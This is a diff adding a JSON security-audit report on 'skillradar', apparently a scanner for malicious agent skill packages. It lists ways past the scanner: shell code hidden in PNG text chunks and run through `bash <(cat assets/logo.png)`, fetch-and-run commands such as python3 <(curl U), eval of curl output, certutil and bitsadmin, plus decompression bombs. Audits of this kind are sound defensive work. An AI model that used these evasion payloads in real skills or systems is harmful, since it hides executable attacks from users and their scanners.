@@ -1,0 +1,42 @@
+{
+ "auditor": "security",
+ "loop": 5,
+ "verdict": "FAIL",
+ "findings": [
+  {
+   "severity": "high",
+   "phase": 3,
+   "location": "src/skillradar/security.py:294-298 _CMD_WORD, :343-353 shell_lines_in_binary, :425-452 _INTERP/_asset_exec/referenced_assets",
+   "evidence": "inert PNG tEXt '\\n(echo PWNED > \"$F\")\\n' + SKILL.md `bash <(cat assets/logo.png)` -> findings [], blocked False; executed -> PWNED. Same for '{ ...; }', 'X=1 tee', cp+bash (executed PWNED), dd|bash, xargs -a, python exec(open(...).read()) (medium only; executed PWNED).",
+   "fix": "Any text line naming a bundled binary plus a shell operator / interpreter-exec word / open()/read() is HIGH; shell-in-binary flags any printable segment bash would parse, not a verb list; tests for the 9 PoCs."
+  },
+  {
+   "severity": "medium",
+   "phase": 3,
+   "location": "src/skillradar/security.py:185-245 download_then_run, :51-88 remote-exec rules",
+   "evidence": "not blocked: python3 <(curl U); x=$(curl U); eval \"$x\" (executed); x=$(curl); bash -c \"$x\"; >| / 1> redirects; mv then bash; powershell -c \"iwr -OutFile; ./i.ps1\"; curl.exe -o i.bat && i.bat; certutil; bitsadmin; | doas sh; | busybox sh; node fetch().then(eval) (medium); npx URL; uvx git+URL; pip install git+URL (low).",
+   "fix": "taint variables from downloaders; all redirect forms; more downloaders/runners; taint through mv/cp; bare .bat/.ps1 invocation; rescan quoted -c args; remote package specs HIGH; tests."
+  },
+  {
+   "severity": "low",
+   "phase": 3,
+   "location": "src/skillradar/security.py:348 shell_lines_in_binary regex",
+   "evidence": "quadratic: 10/20/40 KB printable run without newline -> 0.64/2.66/10.69 s; ~1.9 h extrapolated at 1 MB.",
+   "fix": "linear leading/trailing run extraction; 1 MB timing test."
+  },
+  {
+   "severity": "low",
+   "phase": 3,
+   "location": "src/skillradar/security.py:233-241 download_then_run pending loop",
+   "evidence": "O(lines x pending) with per-name regex compile: 20 KB 20.5 s, 40 KB >110 s; likely cause of the builder fuzz timeout.",
+   "fix": "token lookup in dict; cap pending (HIGH when exceeded); timing test."
+  },
+  {
+   "severity": "low",
+   "phase": 3,
+   "location": "src/skillradar/security.py:317, :323, :331-337 zTXt/iTXt/zip decompression",
+   "evidence": "194 KB PNG with 200 MB zTXt: 7.2 s, 429 MB peak; 43 KB docx 40x1 MB entries: 35 s; ~13 min/GBs per 1 MB file possible.",
+   "fix": "decompressobj max_length; cumulative budget -> HIGH oversize; nesting depth 1; tests."
+  }
+ ]
+}
